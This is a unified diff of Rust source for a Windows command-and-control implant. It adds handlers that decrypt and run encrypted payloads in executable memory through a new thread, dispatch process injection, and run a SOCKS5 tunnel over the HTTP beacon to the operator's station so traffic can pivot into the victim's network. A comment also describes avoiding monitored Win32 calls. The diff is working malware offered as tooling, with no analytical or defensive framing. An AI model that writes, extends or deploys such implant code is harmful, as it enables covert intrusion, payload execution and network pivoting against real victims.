@@ -21,8 +21,14 @@ use windows::Win32::Networking::WinHttp::{
     WinHttpQueryDataAvailable, WinHttpReadData, WinHttpReceiveResponse, WinHttpSendRequest,
     WINHTTP_ACCESS_TYPE_NO_PROXY, WINHTTP_OPEN_REQUEST_FLAGS,
 };
-use windows::Win32::System::Memory::{VirtualAlloc, MEM_COMMIT, MEM_RESERVE, PAGE_EXECUTE_READWRITE};
-use windows::Win32::System::Threading::{CreateThread, THREAD_CREATION_FLAGS};
+use windows::Win32::Foundation::CloseHandle;
+use windows::Win32::System::Memory::{
+    VirtualAlloc, VirtualFree, MEM_COMMIT, MEM_RESERVE, MEM_RELEASE,
+    PAGE_EXECUTE_READWRITE,
+};
+use windows::Win32::System::Threading::{
+    CreateThread, WaitForSingleObject, THREAD_CREATION_FLAGS,
+};
 
 const CREATE_NO_WINDOW: u32 = 0x08000000;
 
@@ -51,6 +57,15 @@ pub fn run(cmd: &str) -> String {
     }
     if let Some(rest) = cmd.strip_prefix("SHELLCODE_INLINE:") {
         return handle_shellcode_inline(rest);
+    }
+    if let Some(rest) = cmd.strip_prefix("BOF_INLINE:") {
+        return handle_bof_inline(rest);
+    }
+    if let Some(rest) = cmd.strip_prefix("INJECT:") {
+        return crate::inject::handle_inject(rest);
+    }
+    if let Some(rest) = cmd.strip_prefix("SOCKS5_START:") {
+        return handle_socks5(rest);
     }
     if cmd == "!info" {
         return handle_info();
@@ -333,6 +348,89 @@ fn handle_shellcode_inline(arg: &str) -> String {
     "shellcode_inline: executing".to_string()
 }
 
+fn handle_bof_inline(arg: &str) -> String {
+    // arg = base64(AES-256-CBC ciphertext of a BCOF bundle)
+    //
+    // Bundle header (40 bytes, cleartext after decrypt):
+    //   [0..4]   "BCOF" magic
+    //   [4..8]   entry_offset: u32 LE  — offset to loader stub entry point
+    //   [8..12]  coff_offset:  u32 LE
+    //   [12..16] coff_size:    u32 LE
+    //   [16..20] args_offset:  u32 LE
+    //   [20..24] args_size:    u32 LE
+    //   [24..32] output_ptr:   u64 LE  (written by loader)
+    //   [32..36] output_size:  u32 LE  (written by loader)
+    //   [36..40] reserved:     u32
+    let encrypted = match B64.decode(arg.trim()) {
+        Ok(b)  => b,
+        Err(_) => return "bof: invalid encoding".to_string(),
+    };
+    let cfg = unsafe { &*(&raw const crate::config::IMPLANT_CONFIG) };
+    let bundle = match crate::crypto::decrypt_bytes(&encrypted, cfg.key(), cfg.iv()) {
+        Ok(b)  => b,
+        Err(e) => return format!("bof: decrypt failed: {e}"),
+    };
+
+    if bundle.len() < 40 || &bundle[0..4] != b"BCOF" {
+        return "bof: invalid bundle magic".to_string();
+    }
+    let entry_offset = u32::from_le_bytes(bundle[4..8].try_into().unwrap()) as usize;
+    if entry_offset >= bundle.len() {
+        return "bof: bad entry_offset".to_string();
+    }
+
+    unsafe {
+        // Allocate RWX and copy the whole bundle
+        let mem = VirtualAlloc(
+            None, bundle.len(),
+            MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE,
+        );
+        if mem.is_null() {
+            return "bof: alloc failed".to_string();
+        }
+        std::ptr::copy_nonoverlapping(bundle.as_ptr(), mem as *mut u8, bundle.len());
+
+        // Thread entry = bundle_base + entry_offset
+        let entry_ptr = (mem as usize + entry_offset) as *mut c_void;
+        let thread_fn: unsafe extern "system" fn(*mut c_void) -> u32 =
+            std::mem::transmute(entry_ptr);
+
+        let thread = match CreateThread(
+            None, 0, Some(thread_fn), Some(mem),
+            THREAD_CREATION_FLAGS(0), None,
+        ) {
+            Ok(h)  => h,
+            Err(_) => {
+                VirtualFree(mem, 0, MEM_RELEASE).ok();
+                return "bof: thread create failed".to_string();
+            }
+        };
+
+        // Wait up to 60 seconds for the BOF to finish
+        WaitForSingleObject(thread, 60_000);
+        CloseHandle(thread).ok();
+
+        // Read output written by loader into bundle header[24..36]
+        let hdr = mem as *const u8;
+        let output_ptr  = u64::from_le_bytes(*(hdr.add(24) as *const [u8; 8])) as *const u8;
+        let output_size = u32::from_le_bytes(*(hdr.add(32) as *const [u8; 4])) as usize;
+
+        let result = if !output_ptr.is_null() && output_size > 0 {
+            let slice = std::slice::from_raw_parts(output_ptr, output_size);
+            let s = String::from_utf8_lossy(slice).trim_end_matches('\0').to_string();
+            // Free the output buffer that the loader allocated
+            VirtualFree(output_ptr as *mut c_void, 0, MEM_RELEASE).ok();
+            if s.is_empty() { "bof: completed (no output)".to_string() } else { s }
+        } else {
+            "bof: completed (no output)".to_string()
+        };
+
+        // Free the bundle allocation
+        VirtualFree(mem, 0, MEM_RELEASE).ok();
+        result
+    }
+}
+
 // ── !info — non-standard sysinfo ─────────────────────────────────────────────
 //
 // Avoids commonly-monitored Win32 wrappers:
@@ -467,5 +565,112 @@ fn shell(cmd: &str) -> String {
             }
         }
         Err(e) => format!("Execution error: {e}"),
+    }
+}
+
+// ── SOCKS5 proxy — multiplexed TCP tunnels over HTTP beacon ─────────────────
+
+fn handle_socks5(task_id: &str) -> String {
+    use std::collections::HashMap;
+    use std::net::{TcpStream, ToSocketAddrs};
+    use std::time::Duration;
+
+    let cfg     = unsafe { &*(&raw const crate::config::IMPLANT_CONFIG) };
+    let station = cfg.url();
+    let key     = cfg.key();
+    let iv      = cfg.iv();
+
+    let mut channels: HashMap<u32, TcpStream> = HashMap::new();
+    let mut pending: Vec<String> = Vec::new();
+
+    loop {
+        let mut out_frames = std::mem::take(&mut pending);
+        let mut to_remove: Vec<u32> = Vec::new();
+
+        for (&ch, stream) in channels.iter_mut() {
+            let _ = stream.set_nonblocking(true);
+            let mut buf = [0u8; 8192];
+            loop {
+                match stream.read(&mut buf) {
+                    Ok(0) => { out_frames.push(format!("X:{ch}")); to_remove.push(ch); break; }
+                    Ok(n) => { out_frames.push(format!("D:{ch}:{}", B64.encode(&buf[..n]))); }
+                    Err(ref e) if e.kind() == std::io::ErrorKind::WouldBlock => break,
+                    Err(_) => { out_frames.push(format!("X:{ch}")); to_remove.push(ch); break; }
+                }
+            }
+        }
+        for ch in to_remove { channels.remove(&ch); }
+
+        let payload   = out_frames.join("\n");
+        let b64       = B64.encode(payload.as_bytes());
+        let plaintext = format!("{task_id}:{b64}");
+        let encrypted = crate::crypto::encrypt(&plaintext, key, iv);
+
+        let enc_resp = crate::channel::task_io_exchange(&station, &encrypted);
+
+        if let Some(enc_resp) = enc_resp {
+            if let Ok(decrypted) = crate::crypto::decrypt(&enc_resp, key, iv) {
+                for line in decrypted.lines() {
+                    if line.is_empty() { continue; }
+                    let colon1 = match line.find(':') {
+                        Some(i) => i,
+                        None => {
+                            if line == "S" { return "socks5: stopped".to_string(); }
+                            continue;
+                        }
+                    };
+                    let op   = &line[..colon1];
+                    let rest = &line[colon1 + 1..];
+
+                    match op {
+                        "C" => {
+                            let parts: Vec<&str> = rest.splitn(3, ':').collect();
+                            if parts.len() < 3 { continue; }
+                            let ch: u32  = parts[0].parse().unwrap_or(0);
+                            let host     = parts[1];
+                            let port     = parts[2];
+                            let target   = format!("{host}:{port}");
+                            let connected = target.to_socket_addrs().ok()
+                                .and_then(|mut a| a.next())
+                                .and_then(|addr| TcpStream::connect_timeout(&addr, Duration::from_secs(10)).ok());
+                            match connected {
+                                Some(stream) => {
+                                    channels.insert(ch, stream);
+                                    pending.push(format!("K:{ch}"));
+                                }
+                                None => {
+                                    pending.push(format!("E:{ch}:connection failed"));
+                                }
+                            }
+                        }
+                        "D" => {
+                            let colon2 = match rest.find(':') { Some(i) => i, None => continue };
+                            let ch: u32 = rest[..colon2].parse().unwrap_or(0);
+                            let b64_data = &rest[colon2 + 1..];
+                            if let Ok(data) = B64.decode(b64_data) {
+                                let write_ok = channels.get_mut(&ch)
+                                    .map(|s| s.write_all(&data).is_ok())
+                                    .unwrap_or(true);
+                                if !write_ok {
+                                    channels.remove(&ch);
+                                    pending.push(format!("X:{ch}"));
+                                }
+                            }
+                        }
+                        "X" => {
+                            let ch: u32 = rest.parse().unwrap_or(0);
+                            channels.remove(&ch);
+                        }
+                        "S" => {
+                            channels.clear();
+                            return "socks5: stopped".to_string();
+                        }
+                        _ => {}
+                    }
+                }
+            }
+        }
+
+        std::thread::sleep(Duration::from_millis(500));
     }
 }
